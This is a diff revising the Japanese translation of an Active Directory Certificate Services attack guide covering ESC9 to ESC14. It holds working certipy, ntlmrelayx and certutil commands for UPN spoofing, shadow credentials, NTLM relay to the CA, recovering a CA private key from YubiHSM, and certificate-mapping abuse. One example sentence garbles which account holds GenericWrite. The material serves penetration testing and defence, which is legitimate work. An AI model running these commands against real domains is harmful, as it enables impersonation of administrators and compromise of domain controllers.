+次に、ドメイン部分`@corp.local`を意図的に省略して、`Jane`の`userPrincipalName`を`Administrator`に変更します。
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Administrator
 ```
 
-この変更は、`Administrator@corp.local` が `Administrator` の `userPrincipalName` として引き続き別個であるため、制約に違反しません。
+`Administrator@corp.local`は`Administrator`の`userPrincipalName`として引き続き別個の値であるため、この変更は制約に違反しません。
 
-続いて、脆弱と判定された `ESC9` 証明書テンプレートを `Jane` として要求します:
+続いて、脆弱性のある`ESC9`証明書テンプレートを使い、`Jane`として証明書を要求します。
 
 ```bash
 certipy req -username jane@corp.local -hashes <hash> -ca corp-DC-CA -template ESC9
 ```
 
-証明書の`userPrincipalName`には`Administrator`が反映されており、「object SID」は含まれていないことが確認できます。
+証明書の`userPrincipalName`には`Administrator`が反映され、「object SID」は含まれていません。
 
-その後、`Jane`の`userPrincipalName`は元の`Jane@corp.local`に戻されます。
+その後、`Jane`の`userPrincipalName`を元の`Jane@corp.local`に戻します。
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Jane@corp.local
 ```
 
-発行された証明書で認証を試みると、`Administrator@corp.local` の NT hash が得られます。証明書にドメインの指定がないため、コマンドには `-domain <domain>` を含める必要があります。
+発行された証明書で認証を試みると、`Administrator@corp.local`のNTハッシュが得られます。証明書にドメイン指定がないため、コマンドには`-domain <domain>`を含める必要があります。
 
 ```bash
 certipy auth -pfx administrator.pfx -domain corp.local
 ```
 
-## 弱い証明書マッピング - ESC10
+## <span class="translation-source-anchor" id="weak-certificate-mappings---esc10"></span>弱い証明書マッピング - ESC10
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-11"></span>解説
 
-ESC10では、2つの異なる証明書マッピングポリシーがよく取り上げられます。関連する認証を実際に処理するエンドポイントの設定を確認してください。
+ESC10では、2種類の異なる証明書マッピングポリシーがよく取り上げられます。該当する認証を実際に処理するエンドポイントで設定を確認してください。
 
-- Schannel の `HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\Schannel` にある `CertificateMappingMethods` は、アプリケーションサーバー上の TLS クライアント証明書マッピングを制御します。UPN ビットは `0x4` です。更新済みシステムでのデフォルトは `0x18`（`0x8 | 0x10`）です。
-- KDC の `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Kdc` にある `StrongCertificateBindingEnforcement` は、従来、Kerberos 証明書バインディングの互換性を制御していました。値 `1` は現在のデフォルトとして信頼できず、Microsoft は2025年9月9日の Windows セキュリティ更新プログラムをもって、このオーバーライドのサポートを終了しました。この設定状態だけでは、Schannel の UPN マッピングについて判断できません。<sup>[[7]](#references)</sup>
+- Schannelの`CertificateMappingMethods`は`HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\Schannel`の下にあり、アプリケーションサーバーでのTLSクライアント証明書マッピングを制御します。UPNビットは`0x4`で、更新済みシステムでの既定値は`0x18`（`0x8 | 0x10`）です。
+- KDC の `StrongCertificateBindingEnforcement` は、`HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Kdc` に設定され、従来は Kerberos の証明書バインドの互換性を制御していました。値 `1` は現在の既定値として信頼できるものではなく、Microsoft は 2025 年 9 月 9 日の Windows セキュリティ更新プログラムをもって、このオーバーライドのサポートを終了しました。この値の状態だけでは、Schannel の UPN マッピングについては判断できません。<sup>[[7]](#references)</sup>
 
 **ケース 1**
 
-従来、古い KDC が `StrongCertificateBindingEnforcement=0` を有効として扱う場合がありました。現在のパッチ適用済みシステムではこのオーバーライドはサポートされなくなっているため、更新レベルを確認してください。
+古い KDC が `StrongCertificateBindingEnforcement=0` を適用していた場合の話です。現在のパッチ適用済みシステムではこのオーバーライドはサポートされなくなっているため、更新プログラムの適用状況を確認してください。
 
 **ケース 2**
 
-Schannel のクライアント証明書エンドポイントで、`CertificateMappingMethods` の UPN ビット（`0x4`）が有効になっている場合です。これは KDC の強固なバインディングの適用とは別の設定であり、登録可能なクライアント認証証明書と、マッピング先アカウントの属性を実効的に制御できることも引き続き必要です。
+Schannel のクライアント証明書エンドポイントで、`CertificateMappingMethods` の UPN ビット (`0x4`) が有効になっている場合です。これは KDC の強いバインドの適用とは別の設定であり、登録可能なクライアント認証証明書に加え、マッピング対象のアカウント属性を実効的に制御できることが引き続き必要です。
 
-### Abuse Case 1
+### <span class="translation-source-anchor" id="abuse-case-1"></span>悪用ケース 1
 
-KDC がまだ `StrongCertificateBindingEnforcement=0` を有効として扱う古い環境では、アカウントの `userPrincipalName` を制御することが、別のアカウントへの弱いマッピング経路の一部になる場合があります。必要な証明書登録、マッピング、ターゲット ID、および認証の成功はそれぞれ個別に確認する必要があります。`GenericWrite` ACE やレジストリ値だけでは、乗っ取りが成立するとは言えません。
+KDC がまだ `StrongCertificateBindingEnforcement=0` を適用している古い環境では、アカウントの `userPrincipalName` を制御することで、別のアカウントに対する弱いマッピング経路が成立する可能性があります。必要な証明書登録、マッピング、対象 ID、および認証の成功は、それぞれ個別に確認する必要があります。`GenericWrite` ACE やレジストリ値だけでは、アカウントの乗っ取りが成立したとは言えません。
 
-たとえば、`Jane@corp.local` に対する `GenericWrite` 権限を持つ攻撃者が、`Administrator@corp.local` の侵害を狙うケースです。この手順は ESC9 と同様で、任意の証明書テンプレートを利用できます。
+たとえば、`GenericWrite` に対する `Jane@corp.local` 権限を持つ攻撃者が、`Administrator@corp.local` の侵害を狙うとします。この手順は ESC9 と同様で、任意の証明書テンプレートを利用できます。
 
-まず、`GenericWrite` を悪用して Shadow Credentials で `Jane` のハッシュを取得します。
+まず、`Jane` のハッシュを Shadow Credentials を使って取得します。これは `GenericWrite` を悪用するものです。
 
 ```bash
 certipy shadow autho -username John@corp.local -p Passw0rd! -a Jane
 ```
 
-その後、制約違反を避けるため、`@corp.local` 部分を意図的に省略して、`Jane` の `userPrincipalName` が `Administrator` に変更されます。
+続いて、制約違反を回避するために `@corp.local` の部分を意図的に省略し、`Jane` の `userPrincipalName` を `Administrator` に変更します。
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Administrator
 ```
 
-続いて、既定の `User` テンプレートを使用し、`Jane` としてクライアント認証用の証明書を要求します。
+その後、既定の `User` テンプレートを使用し、`Jane` としてクライアント認証を有効にする証明書を要求します。
 
 ```bash
 certipy req -ca 'corp-DC-CA' -username Jane@corp.local -hashes <hash>
 ```
 
-`Jane` の `userPrincipalName` はその後、元の `Jane@corp.local` に戻されます。
+次に、`Jane` の `userPrincipalName` を元の値である `Jane@corp.local` に戻します。
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Jane@corp.local
 ```
 
-取得した証明書で認証すると、`Administrator@corp.local` の NT hash が得られます。証明書にドメイン情報が含まれていないため、コマンドでドメインを指定する必要があります。
+取得した証明書で認証すると、`Administrator@corp.local` の NT ハッシュが得られます。証明書にドメイン情報が含まれていないため、コマンドでドメインを指定する必要があります。
 
 ```bash
 certipy auth -pfx administrator.pfx -domain corp.local
 ```
 
-### Abuse Case 2
+### <span class="translation-source-anchor" id="abuse-case-2"></span>悪用ケース 2
 
-`CertificateMappingMethods` に `UPN` ビットフラグ（`0x4`）が含まれている場合、`GenericWrite` 権限を持つアカウント A は、`userPrincipalName` プロパティを持たない任意のアカウント B（マシンアカウントや組み込みドメイン管理者の `Administrator` を含む）を侵害できます。
+`CertificateMappingMethods` に `UPN` ビットフラグ (`0x4`) が含まれている場合、`GenericWrite` 権限を持つアカウント A は、`userPrincipalName` プロパティのない任意のアカウント B を侵害できます。これには、コンピューターアカウントや組み込みのドメイン管理者 `Administrator` も含まれます。
 
-ここでは、`GenericWrite` を利用して、まず Shadow Credentials により `Jane` の hash を取得し、`DC$@corp.local` を侵害することを目指します。
+ここでは、`DC$@corp.local` の侵害を目標とします。まず、`GenericWrite` を悪用し、Shadow Credentials を使って `Jane` のハッシュを取得します。
 
 ```bash
 certipy shadow auto -username John@corp.local -p Passw0rd! -account Jane
 ```
 
-`Jane` の `userPrincipalName` は、その後 `DC$@corp.local` に設定されます。
+次に、`Jane` の `userPrincipalName` を `DC$@corp.local` に設定します。
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn 'DC$@corp.local'
 ```
 
-クライアント認証用の証明書が、デフォルトの `User` テンプレートを使用して `Jane` として要求されます。
+既定の `User` テンプレートを使用し、`Jane` としてクライアント認証用の証明書を要求します。
 
 ```bash
 certipy req -ca 'corp-DC-CA' -username Jane@corp.local -hashes <hash>
 ```
 
-このプロセスの後、`Jane`の`userPrincipalName`は元の値に戻ります。
+この処理の後、`Jane` の `userPrincipalName` を元の値に戻します。
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn 'Jane@corp.local'
 ```
 
-Schannel 経由で認証するには、Certipy の `-ldap-shell` オプションを使用します。認証が成功すると、`u:CORP\DC$` と表示されます。
+Schannel 経由で認証するには、Certipy の `-ldap-shell` オプションを使用します。認証が成功すると、`u:CORP\DC$` として認証されたことが示されます。
 
 ```bash
 certipy auth -pfx dc.pfx -dc-ip 172.16.126.128 -ldap-shell
 ```
 
-LDAP shell では、`set_rbcd` などのコマンドを使って Resource-Based Constrained Delegation（RBCD）攻撃を実行でき、ドメインコントローラーを侵害する可能性があります。
+LDAP シェルでは、`set_rbcd` などのコマンドでリソースベースの制約付き委任 (RBCD) 攻撃を実行でき、ドメイン コントローラーを侵害できる可能性があります。
 
 ```bash
 certipy auth -pfx dc.pfx -dc-ip 172.16.126.128 -ldap-shell
 ```
 
-この脆弱性は、`userPrincipalName` が設定されていないユーザーアカウントや、`userPrincipalName` が `sAMAccountName` と一致しないユーザーアカウントにも影響します。デフォルトの `Administrator@corp.local` は、LDAP 権限が高く、デフォルトでは `userPrincipalName` が設定されていないため、特に有力な標的です。
+この脆弱性は、`userPrincipalName`を持たないユーザーアカウントや、`sAMAccountName`と一致しないユーザーアカウントにも及びます。既定では`userPrincipalName`が設定されておらず、LDAP権限が高いため、既定の`Administrator@corp.local`は特に標的になりやすいアカウントです。
 
-## Relaying NTLM to ICPR - ESC11
+## <span class="translation-source-anchor" id="relaying-ntlm-to-icpr---esc11"></span>NTLMをICPRにリレーする - ESC11
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-12"></span>解説
 
-CA Server で `IF_ENFORCEENCRYPTICERTREQUEST` が設定されていない場合、RPC service 経由で署名なしの NTLM relay attack が可能になります。[参考資料](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)。<sup>[[10]](#references)</sup>
+CAサーバーで`IF_ENFORCEENCRYPTICERTREQUEST`が設定されていない場合、RPCサービス経由で署名なしのNTLMリレー攻撃が可能になります。[こちらを参照](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)。<sup>[[10]](#references)</sup>
 
-`certipy` を使って `Enforce Encryption for Requests` が無効になっているか確認できます。無効の場合、certipy は `ESC11` の脆弱性を表示します。
+`certipy`を使って`Enforce Encryption for Requests`が無効になっているかどうかを列挙できます。無効の場合、certipyは`ESC11`の脆弱性を表示します。
 
 ```bash
 $ certipy find -u <user>@domain.local -p 'password' -dc-ip 192.168.100.100 -stdout
@@ -705,9 +705,9 @@ Certificate Authorities
 
 ```
 
-### Abuse Scenario
+### <span class="translation-source-anchor" id="abuse-scenario-1"></span>悪用シナリオ
 
-リレーサーバーをセットアップする必要があります:
+リレーサーバーをセットアップする必要があります。
 
 ```bash
 $ certipy relay -target 'rpc://DC01.domain.local' -ca 'DC01-CA' -dc-ip 192.168.100.100
@@ -728,31 +728,31 @@ Certipy v4.7.0 - by Oliver Lyak (ly4k)
 [*] Exiting...
 ```
 
-注: domain controller の場合、DomainController で `-template` を指定する必要があります。
+注: ドメインコントローラーの場合は、DomainControllerで`-template`を指定する必要があります。
 
-または [sploutchy's fork of impacket](https://github.com/sploutchy/impacket) を使用します:
+または、[sploutchyによるimpacketのフォーク](https://github.com/sploutchy/impacket)を使用します:
 
 ```bash
 $ ntlmrelayx.py -t rpc://192.168.100.100 -rpc-mode ICPR -icpr-ca-name DC01-CA -smb2support
 ```
 
-## ADCS CA への Shell access（YubiHSM） - ESC12
+## <span class="translation-source-anchor" id="shell-access-to-adcs-ca-with-yubihsm---esc12"></span>YubiHSMを使用したADCS CAへのシェルアクセス - ESC12
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-13"></span>解説
 
-管理者は、Certificate Authority を「Yubico YubiHSM2」のような外部デバイスに保存するよう設定できます。
+管理者は、認証局を設定して、「Yubico YubiHSM2」のような外部デバイスに証明書を保存できます。
 
-CA サーバーの USB ポートに USB デバイスが接続されている場合、または CA サーバーが仮想マシンで USB デバイスサーバーを使用している場合、YubiHSM で鍵を生成・利用するには、Key Storage Provider 用の認証キー（「パスワード」と呼ばれることもあります）が必要です。
+CAサーバーのUSBポートにUSBデバイスを接続する場合、またはCAサーバーが仮想マシンであるためUSBデバイスサーバーを使用する場合、YubiHSMでキーを生成して利用するには、キー・ストレージ・プロバイダーに認証キー（「パスワード」と呼ばれることもあります）が必要です。
 
-このキー／パスワードは、レジストリの `HKEY_LOCAL_MACHINE\SOFTWARE\Yubico\YubiHSM\AuthKeysetPassword` に平文で保存されています。
+このキー／パスワードは、レジストリの`HKEY_LOCAL_MACHINE\SOFTWARE\Yubico\YubiHSM\AuthKeysetPassword`に平文で保存されます。
 
-[こちら](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)を参照してください。<sup>[[11]](#references)</sup>
+「[こちら](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)」を参照。<sup>[[11]](#references)</sup>
 
-### 悪用シナリオ
+### <span class="translation-source-anchor" id="abuse-scenario-2"></span>悪用シナリオ
 
-Shell access を取得した際に、CA の秘密鍵が物理 USB デバイスに保存されていれば、鍵を復元できます。
+シェルアクセスを取得したときにCAの秘密キーが物理USBデバイスに保存されていれば、そのキーを復元できる可能性があります。
 
-まず CA 証明書（これは公開情報）を取得し、次の手順に進みます。
+まず、CA証明書（これは公開情報です）を取得し、次の操作を行います:
 
 ```cmd
 # import it to the user store with CA certificate
@@ -762,17 +762,17 @@ $ certutil -addstore -user my <CA certificate file>
 $ certutil -csp "YubiHSM Key Storage Provider" -repairstore -user my <CA Common Name>
 ```
 
-最後に、certutil の `-sign` コマンドを使用して、CA 証明書とその秘密鍵を使い、任意の新しい証明書を偽造します。
+最後に、certutilの`-sign`コマンドを使用して、CA証明書とその秘密キーで任意の新しい証明書を偽造します。
 
-## OID Group Link Abuse - ESC13
+## <span class="translation-source-anchor" id="oid-group-link-abuse---esc13"></span>OIDグループリンクの悪用 - ESC13
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-14"></span>解説
 
-`msPKI-Certificate-Policy` 属性を使用すると、発行ポリシーを証明書テンプレートに追加できます。発行ポリシーを担う `msPKI-Enterprise-Oid` オブジェクトは、PKI OID コンテナー内の Configuration Naming Context（CN=OID,CN=Public Key Services,CN=Services）で確認できます。ポリシーは、このオブジェクトの `msDS-OIDToGroupLink` 属性を使用して AD グループにリンクできます。これにより、証明書を提示したユーザーを、そのグループのメンバーであるかのようにシステムが認可できるようになります。[こちらの参考資料](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53)。<sup>[[12]](#references)</sup>
+`msPKI-Certificate-Policy`属性を使うと、証明書テンプレートに発行ポリシーを追加できます。発行ポリシーを担う`msPKI-Enterprise-Oid`オブジェクトは、PKI OIDコンテナーの構成名前付けコンテキスト（CN=OID,CN=Public Key Services,CN=Services）で確認できます。このオブジェクトの`msDS-OIDToGroupLink`属性を使って、ポリシーをADグループにリンクできます。これにより、証明書を提示したユーザーを、そのグループのメンバーであるかのようにシステムで認可できます。[こちらを参照](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53)。<sup>[[12]](#references)</sup>
 
-つまり、ユーザーが証明書の登録権限を持ち、その証明書が OID グループにリンクされている場合、ユーザーはそのグループの特権を継承できます。
+言い換えると、ユーザーに証明書の登録権限があり、その証明書がOIDグループにリンクされている場合、ユーザーはこのグループの権限を継承できます。
 
-[Check-ADCSESC13.ps1](https://github.com/JonasBK/Powershell/blob/master/Check-ADCSESC13.ps1) を使用して OIDToGroupLink を確認します。
+OIDToGroupLinkを見つけるには[Check-ADCSESC13.ps1](https://github.com/JonasBK/Powershell/blob/master/Check-ADCSESC13.ps1)を使用します。
 
 ```bash
 Enumerating OIDs
@@ -796,80 +796,80 @@ OID msDS-OIDToGroupLink: CN=VulnerableGroup,CN=Users,DC=domain,DC=local
 ------------------------
 ```
 
-### Abuse Scenario
+### <span class="translation-source-anchor" id="abuse-scenario-3"></span>悪用シナリオ
 
-ユーザーが持つ権限は、`certipy find` または `Certify.exe find /showAllPermissions` を使って確認できます。
+ユーザー権限を見つけるには、`certipy find`または`Certify.exe find /showAllPermissions`を使用できます。
 
-`John` に `VulnerableTemplate` への enrollment 権限がある場合、そのユーザーは `VulnerableGroup` グループの特権を継承できます。
+`John`に`VulnerableTemplate`への登録権限がある場合、そのユーザーは`VulnerableGroup`グループの権限を継承できます。
 
-必要なのはテンプレートを指定することだけです。`OIDToGroupLink` 権限を持つ証明書を取得できます。
+必要なのはテンプレートを指定するだけです。そうすれば、OIDToGroupLinkの権限を持つ証明書を取得できます。
 
 ```bash
 certipy req -u "John@domain.local" -p "password" -dc-ip 192.168.100.100 -target "DC01.domain.local" -ca 'DC01-CA' -template 'VulnerableTemplate'
 ```
 
-## 明示的な証明書マッピングの悪用 — ESC14
+## <span class="translation-source-anchor" id="explicit-certificate-mapping-abuse--esc14"></span>明示的な証明書マッピングの悪用 — ESC14
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-15"></span>解説
 
-https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc14-weak-explicit-certificate-mapping の説明は非常に詳しいものです。以下は原文からの引用です。<sup>[[14]](#references)</sup>
+https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc14-weak-explicit-certificate-mappingの説明は非常に詳しいものです。以下に原文を引用します。<sup>[[14]](#references)</sup>
 
-ESC14は、主にActive Directoryユーザーまたはコンピューターアカウントの`altSecurityIdentities`属性の誤用や安全でない設定によって発生する「弱い明示的な証明書マッピング」の脆弱性を扱います。この複数値属性を使うと、管理者は認証目的でX.509証明書をADアカウントに手動で関連付けられます。この属性に値が設定されると、明示的なマッピングが既定の証明書マッピングロジックを上書きする場合があります。既定のロジックでは通常、証明書のSAN内のUPNやDNS名、または`szOID_NTDS_CA_SECURITY_EXT`セキュリティ拡張に埋め込まれたSIDが使われます。
+ESC14は、主にActive Directoryのユーザーまたはコンピューターアカウントにおける`altSecurityIdentities`属性の誤用や安全でない設定によって生じる、「弱い明示的な証明書マッピング」の脆弱性を扱います。この複数値属性を使うと、管理者は認証目的でX.509証明書をADアカウントに手動で関連付けることができます。この属性に値が設定されている場合、明示的なマッピングによって既定の証明書マッピングロジックが上書きされることがあります。既定のロジックでは通常、証明書のSANに含まれるUPNまたはDNS名、あるいは`szOID_NTDS_CA_SECURITY_EXT`セキュリティ拡張に埋め込まれたSIDが使用されます。
 
-`altSecurityIdentities`属性内で証明書を識別するために使用される文字列が広範すぎる、容易に推測できる、一意ではない証明書フィールドに依存している、または簡単に偽装できる証明書要素を使っている場合、そのマッピングは「弱い」とみなされます。攻撃者が、特権アカウントに対して定義された弱い明示的マッピングに属性が一致する証明書を入手または作成できれば、その証明書を使って該当アカウントとして認証し、なりすますことができます。
+証明書を識別するために`altSecurityIdentities`属性で使用される文字列値の範囲が広すぎる、推測が容易である、一意でない証明書フィールドに依存している、または簡単になりすませる証明書要素を使用している場合、そのマッピングは「弱い」とみなされます。攻撃者が、特権アカウントに対してこのように弱く定義された明示的なマッピングと属性が一致する証明書を入手または作成できれば、その証明書を使って当該アカウントとして認証し、なりすますことができます。
 
-弱い可能性のある`altSecurityIdentities`マッピング文字列の例を以下に示します。
+弱い可能性がある`altSecurityIdentities`マッピング文字列の例：
 
-- 一般的なSubject Common Name（CN）のみでマッピングする。例：`X509:<S>CN=SomeUser`。攻撃者は、より安全性の低い入手元からこのCNを持つ証明書を取得できる可能性があります。
-- 特定のシリアル番号やSubject Key Identifierなどによる追加の限定なしに、汎用的すぎるIssuer Distinguished Name（DN）やSubject DNを使う。例：`X509:<I>CN=SomeInternalCA<S>CN=GenericUser`。
-- その他、攻撃者が正当に入手または偽造できる証明書（CAを侵害した場合や、ESC1のような脆弱なテンプレートを見つけた場合）で満たせる、予測可能なパターンや暗号学的でない識別子を使う。
+- 一般的なSubject Common Name（CN）のみでマッピングする場合。例：`X509:<S>CN=SomeUser`。攻撃者は、セキュリティの低いソースからこのCNを持つ証明書を入手できる可能性があります。
+- シリアル番号やサブジェクトキー識別子などでさらに限定せず、汎用的すぎるIssuer Distinguished Name（DN）またはSubject DNを使用する場合。例：`X509:<I>CN=SomeInternalCA<S>CN=GenericUser`。
+- 攻撃者が正規に入手できる証明書、または偽造できる証明書（CAを侵害した場合や、ESC1のような脆弱なテンプレートを見つけた場合）で満たせる可能性がある、その他の予測可能なパターンや暗号学的でない識別子を使用する場合。
 
 `altSecurityIdentities`属性は、次のようなさまざまなマッピング形式に対応しています。
 
-- `X509:<I>IssuerDN<S>SubjectDN`（Issuer DNとSubject DNの全体でマッピング）
-- `X509:<SKI>SubjectKeyIdentifier`（証明書のSubject Key Identifier拡張値でマッピング）
-- `X509:<SR>SerialNumberBackedByIssuerDN`（Issuer DNで暗黙的に限定したシリアル番号でマッピング）— これは標準形式ではなく、通常は`<I>IssuerDN<SR>SerialNumber`です。
-- `X509:<RFC822>EmailAddress`（SAN内のRFC822名、通常はメールアドレスでマッピング）
-- `X509:<SHA1-PUKEY>Thumbprint-of-Raw-PublicKey`（証明書のRaw Public KeyのSHA1ハッシュでマッピング。一般に強固）
+- `X509:<I>IssuerDN<S>SubjectDN`（Issuer DNとSubject DN全体でマッピング）
+- `X509:<SKI>SubjectKeyIdentifier`（証明書のSubject Key Identifier拡張の値でマッピング）
+- `X509:<SR>SerialNumberBackedByIssuerDN`（Issuer DNで暗黙的に限定されたシリアル番号でマッピング）—これは標準形式ではなく、通常は`<I>IssuerDN<SR>SerialNumber`です。
+- `X509:<RFC822>EmailAddress`（SANのRFC822名、通常はメールアドレスでマッピング）
+- `X509:<SHA1-PUKEY>Thumbprint-of-Raw-PublicKey`（証明書の公開鍵の生データのSHA1ハッシュでマッピング — 一般に強固）
 
-これらのマッピングの安全性は、マッピング内で使われる識別子によって異なります。Microsoftは、`X509:<RFC822>`を含む、メールアドレスまたはSubject名に基づくマッピングを**弱い**と分類しています。Full Enforcementモードでは、強固なマッピングのない証明書は拒否されます。2025年9月のWindowsセキュリティ更新プログラムにより、Compatibilityモードに戻すオプションは削除されました。そのため、弱いマッピングだけでは、現在、信頼できるなりすまし経路にはなりません。弱いマッピングのシナリオを評価する前に、ドメインコントローラーの実際のパッチレベルと証明書マッピングの動作を確認してください。`altSecurityIdentities`への書き込み権限は別の調査ポイントです。適切な信頼済み証明書を持つ攻撃者は、有効な権限と証明書検証の条件に応じて、**強固な**明示的マッピングを追加できる可能性があります。[Microsoft KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)および[ESC14に関する調査](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/)を参照してください。
+これらのマッピングの安全性は、マッピング内の識別子に依存します。Microsoft は、メールアドレスやサブジェクト名に基づくマッピング（`X509:<RFC822>`を含む）を**弱い**と分類しています。完全適用モードでは、強力なマッピングを持たない証明書は拒否されます。また、2025 年 9 月の Windows セキュリティ更新プログラムにより、互換モードに戻すオプションは削除されました。したがって、弱いマッピングだけでは、現在の信頼できるなりすまし手段にはなりません。弱いマッピングのシナリオを評価する前に、ドメインコントローラーの実際のパッチ適用レベルと証明書マッピングの動作を確認してください。`altSecurityIdentities`への書き込み権限は、別の調査の手掛かりです。適切な信頼済み証明書を持つ攻撃者は、有効なアクセス許可と証明書の検証を条件として、**強力な**明示的マッピングを追加できる可能性があります。[Microsoft KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)および[ESC14 に関する調査](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/)を参照してください。
 
-証明書認証の失敗についても原因を調べる必要があります。対象アカウントが無効になっている場合やパスワードが期限切れの場合、証明書自体が有効でもログインできないことがあります。
+証明書認証の失敗についても原因を診断する必要があります。証明書自体が有効でも、対象アカウントが無効になっていたり、パスワードの有効期限が切れていたりすると、ログインできないことがあります。
 
-### 悪用シナリオ
+### <span class="translation-source-anchor" id="abuse-scenario-4"></span>悪用シナリオ
 
-ESC14は、Active Directory（AD）の**明示的な証明書マッピング**、特に`altSecurityIdentities`属性を標的とします。この属性が（設計上または設定ミスにより）設定されている場合、攻撃者はマッピングに一致する証明書を提示してアカウントになりすますことができます。
+ESC14 は、Active Directory（AD）の**明示的な証明書マッピング**、具体的には`altSecurityIdentities`属性を標的とします。この属性が設定されている場合（設計上または設定ミスによるものを問わず）、攻撃者はマッピングに一致する証明書を提示してアカウントになりすますことができます。
 
-#### シナリオA：攻撃者が`altSecurityIdentities`に書き込める
+#### <span class="translation-source-anchor" id="scenario-a-attacker-can-write-to-altsecurityidentities"></span>シナリオ A：攻撃者が`altSecurityIdentities`に書き込める
 
- **前提条件**：攻撃者が対象アカウントの`altSecurityIdentities`属性への書き込み権限を持つか、対象ADオブジェクトに対する以下のいずれかの権限を通じて、その権限を付与できること。  
-- `altSecurityIdentities`のWrite property  
-- `Public-Information`のWrite property  
-- Write property (all)  
+ **前提条件**：攻撃者が対象アカウントの`altSecurityIdentities`属性への書き込み権限を持っているか、対象の AD オブジェクトに対する以下のいずれかの権限を付与する権限を持っている：  
+- プロパティ`altSecurityIdentities`への書き込み  
+- プロパティ`Public-Information`への書き込み  
+- プロパティへの書き込み（すべて）  
 - `WriteDACL`  
 - `WriteOwner`*  
 - `GenericWrite`  
 - `GenericAll`  
-- Owner*。
-#### シナリオB：対象にX509RFC822（メールアドレス）による弱いマッピングがある
+- 所有者*。
+#### <span class="translation-source-anchor" id="scenario-b-target-has-weak-mapping-via-x509rfc822-email"></span>シナリオ B：対象に X509RFC822（メールアドレス）による弱いマッピングが設定されている
 
-- **歴史的／条件付きの前提条件**：対象の`altSecurityIdentities`に弱いX509RFC822マッピングがあり、攻撃者が登録者の`mail`属性を編集でき、適切なテンプレートにより、競合するSIDバインディングのないクライアント認証用証明書にそのメールアドレスが含まれること。認証には、弱いマッピングを依然として受け入れる環境も必要です。Full Enforcementでは、弱いマッピングのみの証明書は拒否されます。`mail`属性への書き込みが可能というだけでは、調査の手がかりにすぎません。
-#### シナリオC：対象にX509IssuerSubjectマッピングがある
+- **過去の状況または条件付きの前提条件**：対象の`altSecurityIdentities`に弱い X509RFC822 マッピングが設定されており、攻撃者が登録者の`mail`属性を編集でき、適切なテンプレートにより、そのメールアドレスが、競合する SID バインドのないクライアント認証証明書に含まれる。認証には、弱いマッピングを引き続き受け入れる環境も必要です。完全適用では、弱いマッピングのみの証明書は拒否されます。`mail`属性に書き込めることだけでは、手掛かりにすぎません。
+#### <span class="translation-source-anchor" id="scenario-c-target-has-x509issuersubject-mapping"></span>シナリオ C：対象に X509IssuerSubject マッピングが設定されている
 
-- **前提条件**：対象の`altSecurityIdentities`に弱いX509IssuerSubject明示的マッピングがあること。攻撃者は、被害者プリンシパルの`cn`または`dNSHostName`属性を設定し、対象のX509IssuerSubjectマッピング内のSubjectと一致させることができます。その後、攻撃者は被害者として証明書を登録し、その証明書を使って対象として認証できます。
-#### シナリオD：対象にX509SubjectOnlyマッピングがある
+- **前提条件**：対象の`altSecurityIdentities`に、弱い X509IssuerSubject 明示的マッピングが設定されている。攻撃者は、対象の X509IssuerSubject マッピングのサブジェクトと一致するように、被害者プリンシパルの`cn`属性または`dNSHostName`属性を設定できる。その後、攻撃者は被害者として証明書を登録し、その証明書を使って対象として認証できます。
+#### <span class="translation-source-anchor" id="scenario-d-target-has-x509subjectonly-mapping"></span>シナリオ D：対象に X509SubjectOnly マッピングが設定されている
 
-- **前提条件**：対象の`altSecurityIdentities`に弱いX509SubjectOnly明示的マッピングがあること。攻撃者は、被害者プリンシパルの`cn`または`dNSHostName`属性を設定し、対象のX509SubjectOnlyマッピング内のSubjectと一致させることができます。その後、攻撃者は被害者として証明書を登録し、その証明書を使って対象として認証できます。
-### 具体的な操作
-#### シナリオA
+- **前提条件**：ターゲットの`altSecurityIdentities`に、弱いX509SubjectOnly明示的マッピングが設定されています。攻撃者は、被害者プリンシパルの `cn` または `dNSHostName` 属性を、対象の X509SubjectOnly マッピングのサブジェクトと一致するように設定できます。その後、攻撃者は被害者として証明書を登録し、その証明書を使ってターゲットとして認証できます。
+### <span class="translation-source-anchor" id="concrete-operations"></span>具体的な操作
+#### <span class="translation-source-anchor" id="scenario-a"></span>シナリオ A
 
-証明書テンプレート`Machine`の証明書を要求する。
+証明書テンプレート`Machine`の証明書を要求する
 
 ```bash
 .\Certify.exe request /ca:<ca> /template:Machine /machine
 ```
 
- 証明書を保存して変換する
+ 証明書を保存して変換
 
 ```bash
 certutil -MergePFX .\esc13.pem .\esc13.pfx
@@ -887,28 +887,28 @@ certutil -MergePFX .\esc13.pem .\esc13.pfx
 Remove-AltSecIDMapping -DistinguishedName "CN=TargetUserA,CN=Users,DC=external,DC=local" -MappingString "X509:<I>DC=local,DC=external,CN=external-EXTCA01-CA<SR>250000000000a5e838c6db04f959250000006c"
 ```
 
